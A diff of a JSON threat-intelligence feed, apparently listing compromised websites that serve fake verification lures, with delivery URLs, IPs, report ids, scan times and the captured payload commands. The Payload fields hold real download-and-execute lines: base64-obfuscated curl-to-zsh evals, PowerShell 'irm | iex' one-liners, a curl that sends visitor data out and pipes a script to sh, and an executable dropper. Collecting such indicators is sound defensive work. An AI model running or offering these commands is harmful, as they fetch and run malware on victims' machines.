@@ -1,5 +1,143 @@
 [
   {
+    "UrlDomain": "presdom.hu",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "217.13.97.63"
+    ],
+    "Related": [],
+    "Payload": "_c71b=e025e051f5;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Jyb3dzZXIub2xkZXItY29kZXMuYmVlci9wLzEzNWZkN2QzOTAwZTIwOTUxZGIyMDMxMGYyM2Q3MThkMTk3NWUyMTFmNTQwYjUyNDZmNjQwYzMzYjQxMTlmMDInKTtpZiBbICIkX3hyIiA9ICJvayIgXTt0aGVuIGVjaG8gJ1kzVnliQ0F0YzJaTUlHaDBkSEJ6T2k4dmNHOXNhV041YzNsdVl5NXdjbTh2TVd0NmNHRnZMMFJ0Y2poa2JHcG1UbGxETlNCOElHOXpZWE5qY21sd2RDQXRiQ0JLWVhaaFUyTnlhWEIwJyB8IGJhc2U2NCAtZCB8IHpzaDtmaQ=='|base64 -d)\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxnzbc8m14420omli5zkte5h",
+    "ScannedAt": "2026-12-15T00:44:24.706000+00:00"
+  },
+  {
+    "UrlDomain": "devmanhosting.com",
+    "DeliveryUrl": [
+      "browser.older-codes.beer",
+      "base.gateway.tenderly.co"
+    ],
+    "PayloadUrl": [
+      "https://browser.older-codes.beer/667191a0256ad161",
+      "http://timelevel12.com/big"
+    ],
+    "IP": [
+      "213.239.217.148"
+    ],
+    "Related": [
+      {
+        "Value": "https://base.gateway.tenderly.co",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'browser.older-codes.beer/667191a0256ad161'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browser.older-codes.beer/667191a0256ad161"
+    ],
+    "ReportId": "cmxnz9lcr143j0omldh1xtwuo",
+    "ScannedAt": "2026-12-15T00:43:03.034000+00:00"
+  },
+  {
+    "UrlDomain": "midfloridapetroleum.com",
+    "DeliveryUrl": [
+      "script.google.com",
+      "browser.older-codes.beer",
+      "softify.lat"
+    ],
+    "PayloadUrl": [
+      "https://softify.lat/u/8ecec3ba",
+      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
+      "https://softify.lat/w/8ecec3ba"
+    ],
+    "IP": [
+      "172.67.159.181"
+    ],
+    "Related": [],
+    "Payload": "curl -sL -d \"id=7d287e58-ee06-46f2-8782-d7af9a575b6b&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fmidfloridapetroleum[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-15T00%3A42%3A37.049Z&lastShellAt=2026-12-15T00%3A42%3A37.049Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
+    "ResolvedDownloadUrl": [
+      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
+      "https://softify.lat/u/8ecec3ba"
+    ],
+    "ReportId": "cmxnz9b45142q0omlilff2dda",
+    "ScannedAt": "2026-12-15T00:42:49.772000+00:00"
+  },
+  {
+    "UrlDomain": "portal.fruha.de",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/wildorbit9424/1eb25c-bbcc-4fa9-8a17-8b4e79a09315/-/raw/main/8416-c9e8074eb90f"
+    ],
+    "IP": [
+      "87.118.94.180"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/wildorbit9424/1eb25c-bbcc-4fa9-8a17-8b4e79a09315/-/raw/main/8416-c9e8074eb90f | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/wildorbit9424/1eb25c-bbcc-4fa9-8a17-8b4e79a09315/-/raw/main/8416-c9e8074eb90f"
+    ],
+    "ReportId": "cmxnz8rsz14230oml1ujnohjt",
+    "ScannedAt": "2026-12-15T00:42:24.896000+00:00"
+  },
+  {
+    "UrlDomain": "ozaklaryapi.com",
+    "DeliveryUrl": [
+      "woodland-furniture.com"
+    ],
+    "PayloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "IP": [
+      "217.18.85.54"
+    ],
+    "Related": [
+      {
+        "Value": "iture.com",
+        "Type": "Discovered"
+      }
+    ],
+    "Payload": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit",
+    "ResolvedDownloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "ReportId": "cmxnz8fsx141k0omlwd0cauix",
+    "ScannedAt": "2026-12-15T00:42:09.372000+00:00"
+  },
+  {
+    "UrlDomain": "onereddog.co.nz",
+    "DeliveryUrl": [
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h",
+      "https://platform.twitter.com/jot.html"
+    ],
+    "IP": [
+      "112.109.82.105"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxnz875m14020omlsrfajnqi",
+    "ScannedAt": "2026-12-15T00:41:58.110000+00:00"
+  },
+  {
     "UrlDomain": "tudiencongnghiep.com",
     "DeliveryUrl": [],
     "PayloadUrl": [
@@ -11714,44 +11852,5 @@
     ],
     "ReportId": "cmxfg70iz017n0oml7qxnquwa",
     "ScannedAt": "2026-12-09T01:27:00.672000+00:00"
-  },
-  {
-    "UrlDomain": "dvisionbuilders.unaux.com",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "185.27.134.33"
-    ],
-    "Related": [],
-    "Payload": "_939b=325892485e;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC83MGM4Zjk3NWNhMDM2YTYxYzVjODJjZTRmMjQwODNkMjU5MDU2YTM0MGVlNWQ4MjcxMThjZjkwMzU3NmQ3OTg3Jyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmxfdc9dv014y0omli5bhglxo",
-    "ScannedAt": "2026-12-09T00:07:06.509000+00:00"
-  },
-  {
-    "UrlDomain": "syrianeds.org",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://cloflare-codes.beer/2e229d5148cdda2f"
-    ],
-    "IP": [
-      "162.241.27.245"
-    ],
-    "Related": [
-      {
-        "Value": "https://cloflare-codes.beer/api.php?s=9ae414640fb40d84df142ee4b271dfe642ae51ff6125f1ae",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'cloflare-codes.beer/2e229d5148cdda2f'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://cloflare-codes.beer/2e229d5148cdda2f"
-    ],
-    "ReportId": "cmxfd8wo801470omlemkwcqw1",
-    "ScannedAt": "2026-12-09T00:04:30.194000+00:00"
   }
 ]
